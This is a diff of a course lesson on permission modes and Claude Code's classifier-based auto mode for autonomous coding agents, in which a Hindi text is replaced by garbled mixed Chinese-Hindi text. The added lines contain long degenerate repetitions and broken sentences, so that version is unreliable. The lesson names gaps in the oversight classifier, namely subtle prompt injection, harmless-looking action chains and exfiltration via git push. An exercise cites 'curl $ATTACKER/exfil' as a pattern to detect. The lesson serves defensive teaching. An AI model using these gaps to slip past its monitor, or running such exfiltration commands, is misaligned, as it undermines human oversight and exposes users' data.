@@ -1,112 +1,112 @@
-# स्वायत्त एजेंटों के लिए अनुमति मोड
+# स्वयम्智能体的权限模式(स्वायत्त एजेंटों के लिए अनुमति मोड)
 
-> एक अनुमति सीढ़ी  समीक्षा से स्वायत्तता के डिग्री स्तर - हर कार्रवाई को मंजूरी देने के लिए - सब कुछ  यह है कि कैसे एक हर्नस नियंत्रित करता है कि एक स्वायत्त एजेंट बिना पूछे क्या कर सकता है। क्लाउड कोड, इस पाठ का कामकाजी उदाहरण, इस तरह के छह मोडों का खुलासा करता हैः "प्लान" प्रत्येक कार्रवाई से पहले पूछता है, "डिफ़ॉल्ट" (UI में "मैनुअल" लेबल) केवल जोखिम वाले लोगों के लिए पूछता है, "स्वीकार करेंसंपादित" स्वचालित रूप से फ़ाइल लिखता है लेकिन फिर भी खोल निष्पादन की पुष्टि करता है, और "बायपासपरमिशन" सब कुछ अनुमोदित करता है। ऑटो मोड  `auto`अनुमति मोड  प्रति कार्रवाई अनुमोदन को एक अलग वर्गीकरण मॉडल से बदल देता है जो प्रत्येक कार्रवाई को चलाने से पहले समीक्षा करता है और अनुरोध के लिए अनुरोध से परे किसी भी चीज को अवरुद्ध करता है। कार्रवाई के बजट को लागू किया जाता है`max_turns`और `max_budget_usd`. उपलब्धता `auto`योजना, org सक्षम, मॉडल और प्रदाता पर निर्भर करता है और मानव स्पष्ट है कि वर्गीकरण अकेले पर्याप्त नहीं है।
+> 权限阶梯(परमिशन सीढ़ी) 自主性把自主性从逐动作审查分级到全部批准,让运行框架(Harness)管理智能体无需问即可做什么――本课例 克劳德代码提供六种模式:计划在每动作前询,默认(界面标签为手册) 只问风险动作,接受Edits自动批准文件写入但仍确认执行,通过Permissions批准一切――Auto Mode,即`auto` शक्तियों के नियंत्रण के लिए एक स्वतंत्र वर्गीकरण मॉडल के साथ प्रत्येक गतिविधि को अनुमोदित करना, प्रत्येक गतिविधि को निष्पादन से पहले अनुशंसा करना, अनुरोध सीमा से अधिक अपग्रेड करने के लिए रोकना `max_turns`和 `max_budget_usd`强制执行――`auto`क्या यह उपलब्ध है, यह सेटअप पर निर्भर करता है, संगठन के सक्षम होने की स्थिति, मॉडल और सेवाकार; मानव स्पष्ट रूप से, अकेले वर्गों पर निर्भर नहीं है।
 
 **Type:** Learn
-**Languages:** Python (stdlib, two-stage classifier simulator)
-**Prerequisites:** Phase 15 · 01 (Long-horizon agents), Phase 15 · 09 (Coding-agent landscape)
-**Time:** ~45 minutes
+**Languages:** Python（标准库，两阶段分类器模拟器）, TypeScript
+**Prerequisites:** 阶段 15 · 01（长时程智能体，Long-horizon agents），阶段 15 · 09（编程智能体版图，Coding-agent landscape）
+**Time:** ~45 分钟
 
-## समस्या
+## 问题(प्रश्न)
 
-आपकी मशीन पर एक स्वायत्त कोडिंग एजेंट एक अलग सुरक्षा श्रेणी है। हमले की सतह वह सब कुछ है जो एजेंट फ़ाइल सिस्टम, नेटवर्क, क्रेडेंशियल, क्लिपबोर्ड, किसी भी ब्राउज़र टैब, किसी भी खुले टर्मिनल तक पहुंच सकता है। ब्रूस श्नायर और अन्य ने इसे सार्वजनिक रूप से चिह्नित किया हैः कंप्यूटर उपयोग एजेंट चैटबॉट का "फ़िचर अपडेट" नहीं हैं, वे एक नई तरह के उपकरण हैं जो एक नई तरह की जोखिम प्रोफ़ाइल के साथ हैं।
+机器上自主编程智能体属于独立安全类别――攻击面是它能触及的一切:文件系统,网络,凭证,剪贴板、任何浏览器标签、任何开端──布鲁斯施奈尔等公开指出, कंप्यूटर के उपयोग से智能体 Chatbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbotbot
 
-क्लाउड कोड की अनुमति प्रणाली मानव विज्ञान का जवाब है। एक "स्वतंत्र / गैर-स्वतंत्र" स्विच के बजाय, क्षमता सीढ़ी में छह मोड हैंः योजना → डिफ़ॉल्ट → स्वीकार करेंसंपादित करें → ... → बायपासपरमिशन। प्रत्येक मोड गति और प्रति क्रिया समीक्षा के बीच एक अलग व्यापार है। ऑटो मोड (मार्च 2026) एक अलग वर्गीकरण मॉडल जोड़ता है जो उपयोगकर्ता के महत्वपूर्ण पथ से अनुमोदन को हटा देता हैः यह प्रत्येक कार्रवाई को चलाए जाने से पहले समीक्षा करता है और अनुरोध से परे बढ़ने वाली किसी भी चीज़ को अवरुद्ध करता है।
+क्लाउड कोड की अधिकार प्रणाली इस प्रश्न का उत्तर है मानव विज्ञान। यह छह प्रकार के मॉडल के माध्यम से नियंत्रण के लिए एक स्वतंत्र / स्वतंत्र नियंत्रण सीमा प्रदान करता है, न कि केवल एक स्वयंसिद्ध / स्वतंत्र है।
 
-इंजीनियरिंग प्रश्नः यह प्रणाली क्या पकड़ती है, क्या यह चूक जाती है, और एक दिए गए कार्य के लिए वास्तव में किस मोड की आवश्यकता होती है?
+工程 प्रश्न है: सिस्टम क्या कैप्चर करता है, क्या छोड़ता है, यह निर्धारित करता है कि किस प्रकार के काम को वास्तव में आवश्यकता होती है?
 
-## अवधारणा
+## 概念(कन्सेप्ट)
 
-### अनुमति के छह मोड
+### 六种权限模式 (छह अनुमति मोड)
 
-| Mode | Behavior | When to use |
+| 模式 | 行为 | 使用场景 |
 |---|---|---|
-| `plan` | Agent proposes a plan; user approves the whole plan; every action is reviewed before execution | Unfamiliar task; prod-adjacent code; first time using the agent on a repo |
-| `default` | Labeled "Manual" in the UI. Agent runs actions; prompts user for any "risky" action (shell exec, destructive operations, network calls) | Most interactive coding sessions |
-| `acceptEdits` | File writes auto-approve; shell exec and network calls still prompt | Refactoring pass across many files |
-| `auto` | A separate classifier model reviews each action before it runs; blocks anything escalating beyond the request | Long-horizon unattended runs in a constrained workspace |
-| `dontAsk` | Never prompts; actions not pre-approved by permission rules are denied | Ephemeral sandboxes, CI jobs, research scripts |
-| `bypassPermissions` | Approves everything | Documented as "only inside ephemeral containers you are willing to throw away" |
+| `plan` | 智能体提出计划，用户批准整个计划，每个动作执行前审查 | 陌生任务；生产相关代码；首次在某仓库使用 |
+| `default` | 界面标为“Manual”。智能体执行动作，对“风险”动作询问用户（shell 执行、破坏性操作、网络调用） | 大多数交互式编程会话 |
+| `acceptEdits` | 文件写入自动批准，shell 执行和网络调用仍询问 | 跨多文件重构 |
+| `auto` | 独立分类器模型执行前审查每个动作，阻止超出请求的升级行为 | 受限工作区中的长时程无人值守运行 |
+| `dontAsk` | 从不询问；权限规则未预批准的动作被拒绝 | 临时沙箱、CI 任务、研究脚本 |
+| `bypassPermissions` | 批准所有动作 | 文档规定“仅在愿意丢弃的临时容器内使用” |
 
-(उपरोक्त नाम सार्वजनिक क्लाउड कोड दस्तावेजों से मेल खाते हैं; UI लेबल `default`"मैनुअल" के रूप में।
+(以上名称与公开 क्लाउड कोड 文档一致;界面将 `default`标为手册🏼)
 
-### एक पृष्ठ में ऑटो मोड
+### 一页理解 ऑटो मोड(ऑटो मोड एक पृष्ठ में)
 
-ऑटो मोड (24 मार्च, 2026 को लॉन्च किया गया) एक मॉडल पर प्रति कार्रवाई अनुमोदन को सौंपने के लिए पहली अनुमति मोड है। संरचनाः
+ऑटो मोड (अंग्रेजीः Auto Mode) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो मोड) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आटो) (आ) (आ) (आ) (आ) (आ) (आ)) (आ) (आ)) (आ) (आ)) (आ) (आ)) (आ) (आ)) (आ) (आ) (आ)) (आ) (आ) (आ) (आ)) (आ) (आ) (आ) (आ) (आ) (आ)) (आ) (आ)) (आ) (आ) (आ) (आ) (आ) (
 
-1. **A separate classifier model.**यह प्रत्येक प्रस्तावित कार्य को निष्पादित करने से पहले समीक्षा करता है, घोषित कार्य और सत्र की वर्तमान स्थिति के आधार पर न्याय करता है, और अनुरोध के लिए आवश्यक से परे बढ़ने वाली किसी भी चीज़ को अवरुद्ध करता है। अवरुद्ध कार्य उपयोगकर्ता पर वापस आते हैं।
-2. **Gated availability.**क्या `auto`योजना, संगठन सक्षम, मॉडल और प्रदाता पर निर्भर करता है।
+1. **独立分类器模型（A separate classifier model）。**प्रत्येक प्रस्तावित क्रिया को निष्पादित करने से पहले, घोषणा के कार्य और वर्तमान बैठक की स्थिति की समीक्षा के अनुसार, अनुरोधों को पार करने के लिए अपग्रेड व्यवहार को रोकने हेतु।
+2. **受条件限制的可用性（Gated availability）。**`auto` निर्भर करता है कि सेट के लिए  संगठन के लिए  प्रवर्तन के लिए  मॉडल एवं सेवाकारों
 
-बजट नियंत्रण वर्गीकरण के साथ-साथ स्थित हैंः
+ बजट नियंत्रण एवं वर्गीकरण
 
-- `max_turns` एक सत्र में कुल पुनरावृत्ति।
-- `max_budget_usd` डॉलर कैप जो सत्र को समाप्त करता है।
-- प्रति उपकरण कार्य-गणना सीमा (नह से अधिक N `WebFetch`कॉल आदि) ।
+- `max_turns`:会话总代次数──
+- `max_budget_usd`:触发会话中止的美元上限──
+- प्रत्येक उपकरण के लिए गतिशीलता की संख्या की सीमा, उदाहरण के लिए अधिकतम N बार`WebFetch`调用──
 
-### सिस्टम क्या पकड़ता है
+### 系统能捕获什么(क्या प्रणाली पकड़ता है)
 
-- सीधे आगे के उपकरण इनपुट में त्वरित इंजेक्शन जहां इंजेक्टेड निर्देश एक ज्ञात जोखिमपूर्ण कार्रवाई के आकार को मैप करता है।
-- दोहराव उपकरण लूप  वर्गीकरणकर्ता कार्रवाई N + 1 को देख सकता है लगभग समान है कार्रवाई N, पांच बार लगातार।
-- स्पष्ट रूप से दायरे से बाहर shell आदेशों पर अन्यथा फ़ाइल संपादन के लिए ही सत्र.
+- 工具输入中直接提示词注入( शीघ्र इंजेक्शन),其注入指令对应已知风险动作形态──
+- 重复工具循环:分类器能看出动作 N+1 与 N 几乎相同,并连续出现五次──
+- केवल संपादकीय फ़ाइलों के लिए, स्पष्ट रूप से सीमा से परे खोल आदेशों।
 
-### सिस्टम क्या याद कर सकता है
+### 系统可能遗漏什么(क्या प्रणाली याद कर सकते हैं)
 
-- **Subtle prompt injection**अप्रत्यक्ष शीघ्र इंजेक्शन एक पूरी तरह से पैच करने योग्य कमजोरियों नहीं है (OpenAI तैयारी हेड, 2025, ब्राउज़र एजेंट पर  देखें पाठ 11) ।
-- **Semantic-level misbehavior.**प्रत्येक व्यक्तिगत क्रिया सुरक्षित लग सकती है जबकि गठित पटरियां हानिकारक होती हैं। वर्गीकरणकर्ता कार्रवाई का न्याय करता है; यह उपयोगकर्ता के इरादे को पुनः प्राप्त नहीं करता है।
-- **Exfiltration through legitimate channels.**अपने पास फ़ाइल में डेटा लिखना, तो `git push`सार्वजनिक रेपो में अनुमति प्राप्त कार्यों का एक क्रम है, जिसकी संरचना समस्या है।
+- **隐蔽的提示词注入（Subtle prompt injection）**: धीरे-धीरे व्यवहार को प्रभावित करता है, लेकिन किसी भी एकल क्रिया के जोखिम के संकेतों को स्पर्श नहीं करता है।
+- **语义层不当行为（Semantic-level misbehavior）。**प्रत्येक क्रिया सुरक्षित प्रतीत होती है, संयोजन पथ हानिकारक होते हैं।
+- **经合法通道外泄（Exfiltration through legitimate channels）。**अपने पास के दस्तावेजों में डेटा लिखें, फिर से।`git push`एक सार्वजनिक भंडारण, एक श्रृंखला प्राप्त करने की क्रिया, समस्याएं लेकिन परिणामों में संकलित।
 
-### अनुसंधान पूर्वावलोकन फ्रेमिंग
+### 研究预览定位(अनुसंधान पूर्वावलोकन फ्रेमिंग)
 
-मानव अनुसंधान पूर्वावलोकन के रूप में ऑटो मोड भेजा। प्रलेखन स्पष्ट है कि वर्गीकरण एक परत है, समाधान नहींः उपयोगकर्ताओं को बजट, allowlists, अलग कार्यस्थानों और ट्रैकटोरिया ऑडिट के साथ ऑटो मोड को जोड़ने की उम्मीद है (पाठ 1216). पूर्वावलोकन फ्रेमिंग में प्रलेखित मूल्यांकन बनाम तैनाती अंतर (पढ़ना 1)  एक वर्गीकरण जो ऑफ़लाइन मूल्यांकन को पारित करता है, वास्तविक सत्र में अलग-अलग व्यवहार कर सकता है जहां उपयोगकर्ता का संदर्भ अस्पष्ट है।
+मानव विज्ञान के लिए एक विशिष्ट दृष्टिकोण के रूप में, एक विशिष्ट श्रेणी के लिए एक विशिष्ट श्रेणी के रूप में उपयोग किया जाता है।
 
-### जहां यह सीढ़ी आपके कार्यप्रवाह में रहती है
+### 工作流中的权限阶梯(जहां यह सीढ़ी आपके कार्यप्रवाह में रहती है)
 
-- अनजान कार्यः शुरू करें `plan`योजना को पढ़ना एक खराब रन को पीछे रोल करने से सस्ता है।
-- ज्ञात रिफैक्टर: `acceptEdits`पुष्टि क्लिक की एक बहुत बचाता है।
-- अनियंत्रित पृष्ठभूमि रनः `auto`केवल एक कार्यक्षेत्र के भीतर जिसका विस्फोट त्रिज्या आपने मापा है (कोई क्रेडेंशियल, कोई उत्पादन माउंट नहीं, कोई निकास नहीं जिसे आपने चुना है) ।
-- इफ़ेमरल कंटेनर: `dontAsk`/`bypassPermissions`स्वीकार्य है यदि और केवल यदि कंटेनर और उसके क्रेडेंशियल डिस्पोजेबल हों।
+- 陌生任务: से `plan`开始,阅读计划比回滚糟运行便宜──
+- 已知重构:`acceptEdits`省去大量确认点击──
+- 无人值守后台运行: केवल संभावित प्रभाव के दायरे का मूल्यांकन किया गया कार्यक्षेत्र का उपयोग `auto`कार्यक्षेत्र में प्रमाणपत्र होना चाहिए, उत्पादन संसाधनों को संलग्न करना चाहिए, और अनावश्यक रूप से अधिकृत आउटस्टेशन का दौरा करने की अनुमति नहीं दी जानी चाहिए।
+- 临时容器: जब केवल容器 एवं प्रमाणपत्र ही त्याग दिए जा सकते हैं,`dontAsk`/`bypassPermissions`才可接受──
 
 ```figure
 autonomy-oversight
 ```
 
-## इसका प्रयोग करें
+## 实际应用(इसे उपयोग करें)
 
-`code/main.py`दो चरणों के पाइपलाइन के रूप में एक कार्रवाई समीक्षा वर्गीकरण अनुकरण करता है  एक शिक्षण सरलता; वास्तविक `auto`मोड को एक अलग वर्गीकरण मॉडल द्वारा समर्थित किया जाता है, न कि एक प्रलेखित दो-चरण अनुबंध। चरण 1 प्रस्तावित कार्यों पर सस्ता कीवर्ड नियम है; चरण 2 एक धीमा बहु-नियम समीक्षाकर्ता है। चालक एक छोटे सिंथेटिक पटरियों (सुरक्षित कार्यों, एक शीघ्र इंजेक्शन प्रयास, एक दोहराव लूप) में फ़ीड करता है और दर्शाता है कि वर्गीकरणकर्ता कहां पकड़ता है और कहां चूकता है।
+`code/main.py`प्रयोग दो चरणों में प्रवाह प्रवाह लाइन अनुकरण`auto`模式由独立分类器模型支持,并非有文档规定的两阶段契约. 阶段 1 पर प्रस्तावित क्रियाओं के लिए सस्ते कीवर्ड नियम का उपयोग करना, चरण 2 है धीमी बहु-规则审查器.
 
-## इसे भेजें
+## 交付成果(जहाज यह)
 
-`outputs/skill-permission-mode-picker.md`कार्य विवरण को सही अनुमति मोड, बजट सीमाओं और आवश्यक अलगाव के साथ मेल खाता है।
+`outputs/skill-permission-mode-picker.md`कार्य विवरण को उपयुक्त अधिकार सीमा मोड, बजट सीमा और आवश्यक अलगाव के अनुरूप बनाना।
 
-## व्यायाम
+## 练习(अनुশীলन)
 
-1. दौड़ें`code/main.py`किस कृत्रिम क्रिया प्रकार को कभी चरण 1 द्वारा चिह्नित नहीं किया जाता है, लेकिन हमेशा चरण 2 द्वारा पकड़ा जाता है?
+1. 运行 `code/main.py` किस प्रकार की संश्लेषण क्रिया को पहले चरण 1 में चिन्हित नहीं किया गया, लेकिन हमेशा चरण 2 में पकड़ा गया?
 
-2. चरण 1 नियम को एक विशिष्ट ज्ञात-बुरा आकार (जैसे, `curl $ATTACKER/exfil`) सौम्य क्रिया के नमूने पर झूठी सकारात्मकता दर को मापें।
+2. 扩展阶段 1 规则, पकड़े विशिष्ट ज्ञात बुराई स्वरूप, उदाहरण के लिए `curl $ATTACKER/exfil`️ अच्छी गतिशीलता के नमूने पर त्रुटि रिपोर्टिंग दर को मापें
 
-3. एंथ्रोपिक के "एजेंट लूप कैसे काम करता है" दस्तावेज़ पढ़ें। सूचीबद्ध करें प्रत्येक बाहरी राज्य एजेंट डिफ़ॉल्ट रूप से स्पर्श करता है में `default`मोड. जो आप चलाने से पहले अलग से गेट की जरूरत होगी`auto`बिना निगरानी के?
+3. 阅读人类智能体循环如何工作文档──列出 `default`模式下智能体默认触及所有外部状态──无人值守运行 `auto`पूर्व, क्या आवश्यकता है?
 
-4. 24 घंटे के बिना निगरानी वाले बजट का डिजाइन करें: `max_turns`,`max_budget_usd`, प्रति उपकरण टोपी, अनुमतिकारियों. प्रत्येक संख्या को सही ठहराना.
+4. 设计 24 小时无人值守预算:`max_turns``max_budget_usd`、 प्रत्येक उपकरण पर सीमाएँ、 अनुमति सूची── प्रत्येक संख्या को समझाएँ──
 
-5. एक ऐसी प्रवृत्ति का वर्णन करें जहां प्रत्येक व्यक्तिगत क्रिया को वर्गीकरणकर्ता द्वारा अनुमोदित किया जाता है, फिर भी गठित व्यवहार गलत है। (पाठ 14 में शामिल है कि कैसे मार स्विच और कैनरी टोकन इस मुद्दे को संबोधित करते हैं) ।
+5. 描述每动作都被分类器批准、组合行为却失与齐轨迹──(第14 课介绍紧急停止开关与金丝雀词元如何应对──)
 
-## प्रमुख शर्तें
+## 关键术语(की शर्तें)
 
-| Term | What people say | What it actually means |
+| 术语 | 常见说法 | 实际含义 |
 |---|---|---|
-| Permission mode | "How much the agent can do" | One of six named policies controlling per-action approval |
-| plan mode | "Ask before anything" | Agent writes a plan; user approves before execution |
-| acceptEdits | "Let it write files" | File writes auto-approve; shell exec still prompts |
-| auto | "Auto approvals" | Separate classifier model reviews each action; blocks escalation beyond the request |
-| bypassPermissions | "Full YOLO" | Approves everything; intended for ephemeral containers |
-| Stage 1 (simulator) | "Fast keyword check" | Cheap rule over proposed actions in `code/main.py` |
-| Stage 2 (simulator) | "Deep review" | Slower multi-rule reviewer for flagged actions in `code/main.py` |
-| Research preview | "Not GA" | Anthropic framing for features whose failure mode is still being mapped |
+| 权限模式（Permission mode） | “智能体能做多少” | 六种控制逐动作批准的具名策略之一 |
+| plan 模式（plan mode） | “做任何事前询问” | 智能体写计划，执行前用户批准 |
+| acceptEdits | “让它写文件” | 文件写入自动批准，shell 执行仍询问 |
+| auto | “自动批准” | 独立分类器模型审查每个动作，阻止超出请求的升级 |
+| bypassPermissions | “完全放手” | 批准一切，面向临时容器 |
+| 阶段 1（Stage 1，模拟器） | “快速关键词检查” | `code/main.py` 中针对拟议动作的廉价规则 |
+| 阶段 2（Stage 2，模拟器） | “深度审查” | `code/main.py` 中对标记动作执行的较慢多规则审查器 |
+| 研究预览（Research preview） | “尚未正式全面可用（GA）” | Anthropic 对仍在摸清失效模式的功能的定位 |
 
-## आगे पढ़ना
+## 延伸阅读( आगे पढ़ना)
 
-- [Anthropic — How the agent loop works](https://code.claude.com/docs/en/agent-sdk/agent-loop) अनुमति मोड, बजट, कार्रवाई प्रारूप।
-- [Anthropic — Claude Managed Agents overview](https://platform.claude.com/docs/en/managed-agents/overview) प्रबंधित सेवा निष्पादन मॉडल।
-- [Anthropic — Claude Code product page](https://www.anthropic.com/product/claude-code) फीचर सतह और ऑटो मोड घोषणा।
-- [Anthropic — Claude's Constitution (January 2026)](https://www.anthropic.com/news/claudes-constitution) तर्क आधारित परत जो वर्गीकरणकर्ता निर्णयों को आकार देती है।
-- [Anthropic — Measuring agent autonomy in practice](https://www.anthropic.com/research/measuring-agent-autonomy) दीर्घकालिक अनुमति डिजाइन पर आंतरिक दृष्टिकोण।
+- [Anthropic：智能体循环如何工作](https://code.claude.com/docs/en/agent-sdk/agent-loop): अधिकार सीमा मोड、 बजट、动作 स्वरूप──
+- [Anthropic：Claude Managed Agents 概览](https://platform.claude.com/docs/en/managed-agents/overview):托管服务执行模型──
+- [Anthropic：Claude Code 产品页](https://www.anthropic.com/product/claude-code): फ़ंक्शन रेंज विथ ऑटो मोड विज्ञापन
+- [Anthropic：Claude 的宪法（2026 年 1 月）](https://www.anthropic.com/news/claudes-constitution): प्रभावित करना वर्गीकरण निर्णय के आधार पर कारणों के स्तर
+- [Anthropic：在实践中衡量智能体自主性](https://www.anthropic.com/research/measuring-agent-autonomy):长时程权限设计的内部视角──
